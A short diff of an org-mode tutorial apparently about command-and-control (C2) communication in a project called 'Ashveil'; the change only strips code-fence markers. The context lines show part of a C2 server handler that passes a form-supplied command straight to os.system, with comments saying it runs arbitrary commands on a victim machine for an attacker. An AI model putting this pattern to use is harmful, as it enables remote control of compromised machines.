@@ -1,4 +1,3 @@
-```org
 #+TITLE: Understanding C2 (Command and Control) Communication in Ashveil
 #+AUTHOR: Ashveil Project
 #+OPTIONS: toc:nil num:nil
@@ -69,7 +68,7 @@ In this section, we’ll explore how Ashveil utilizes Command and Control (C2) c
       command = request.form['command']
       os.system(command)  # Executes command on victim machine
       return jsonify(status="Executed", command=command)
-  ```
+ 
 
   This is a simple example that allows the attacker to execute arbitrary system commands on the victim machine via the C2 server.
 
